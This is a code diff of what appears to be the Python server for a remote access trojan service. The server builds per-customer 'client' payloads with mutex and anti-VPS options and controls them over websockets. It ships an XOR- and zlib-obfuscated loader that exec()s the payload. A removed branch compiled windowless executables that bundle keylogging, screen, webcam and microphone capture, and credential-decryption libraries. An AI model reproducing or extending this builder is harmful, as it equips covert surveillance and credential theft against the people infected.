@@ -225,8 +225,8 @@ async def share_client(request: Request, data: ShareData):
     if not session: return JSONResponse({"error": "Not auth"}, status_code=401)
     
     def _do():
-        # Ищем лицензию (билд), к которой относится этот клиент
-        doc = db.collection("client_tokens").document(data.client_id.lower().rsplit('_', 1)[0]).get()
+        license_id = data.client_id.split('__')[0]
+        doc = db.collection("client_tokens").document(license_id).get()
         if not doc.exists: return False, "License not found"
         info = doc.to_dict()
         if info.get("owner") != session["username"]: return False, "Not your client"
@@ -286,8 +286,6 @@ async def build_exe(request: Request, name: str = Form("client"), mutex: str = F
     except FileNotFoundError: return JSONResponse({"error": "client2.py not found"}, status_code=500)
 
     token = secrets.token_urlsafe(24)
-    
-    # Генерируем уникальный LICENSE ID для этого билда
     license_id = f"{safe_name.lower()}_{secrets.token_hex(4)}"
 
     config = {"owner": owner, "server": base_url, "token": token, "license_id": license_id, "mutex": mutex, "antivps": antivps}
@@ -317,54 +315,6 @@ raw = bytes([b ^ key[i % len(key)] for i, b in enumerate(data)])
 exec(zlib.decompress(raw).decode())
 """
         return Response(content=loader, media_type="text/plain", headers={"Content-Disposition": f"attachment; filename={safe_name}.py"})
-
-    elif build_type == "exe":
-        try:
-            try:
-                subprocess.run([sys.executable, "-m", "PyInstaller", "--version"], check=True, capture_output=True)
-            except:
-                subprocess.run([sys.executable, "-m", "pip", "install", "pyinstaller"], check=True, capture_output=True)
-
-            temp_dir = tempfile.mkdtemp()
-            script_path = os.path.join(temp_dir, "client.py")
-
-            with open(script_path, "w", encoding="utf-8") as f:
-                f.write(final_payload)
-
-            cmd = [
-                sys.executable, "-m", "PyInstaller",
-                "--noconfirm", "--onefile", "--noconsole",
-                "--collect-all", "cv2",
-                "--collect-all", "numpy",
-                "--collect-all", "mss",
-                "--collect-all", "websockets",
-                "--collect-all", "sounddevice",
-                "--collect-all", "pycaw",
-                "--collect-all", "PIL",
-                "--hidden-import", "tkinter",
-                "--hidden-import", "websockets",
-                "--hidden-import", "cv2",
-                "--hidden-import", "numpy",
-                "--hidden-import", "sounddevice",
-                "--hidden-import", "pygame",
-                "--hidden-import", "keyboard",
-                "--hidden-import", "win32crypt",
-                "--hidden-import", "PIL",
-                "--hidden-import", "PIL.Image",
-                "--hidden-import", "PIL.ImageTk",
-                "--name", safe_name,
-                script_path
-            ]
-            subprocess.run(cmd, cwd=temp_dir, check=True, capture_output=True)
-
-            exe_path = os.path.join(temp_dir, "dist", f"{safe_name}.exe")
-            if not os.path.exists(exe_path):
-                return JSONResponse({"error": "EXE not built"}, status_code=500)
-
-            return FileResponse(exe_path, media_type="application/octet-stream", headers={"Content-Disposition": f"attachment; filename={safe_name}.exe"})
-
-        except Exception as e:
-            return JSONResponse({"error": f"Build failed: {str(e)}"}, status_code=500)
 
     return JSONResponse({"error": "Unknown build type"}, status_code=400)
 
@@ -504,8 +454,11 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
     await websocket.accept()
     key = client_id.lower()
     
-    # Вытаскиваем license_id из client_id
-    license_id = key.rsplit('_', 1)[0]
+    # Вытаскиваем license_id, разделяя по '__' (двойное подчеркивание)
+    if '__' in key:
+        license_id = key.split('__')[0]
+    else:
+        license_id = key  # fallback для старых клиентов
 
     def _check_owner_license():
         try:
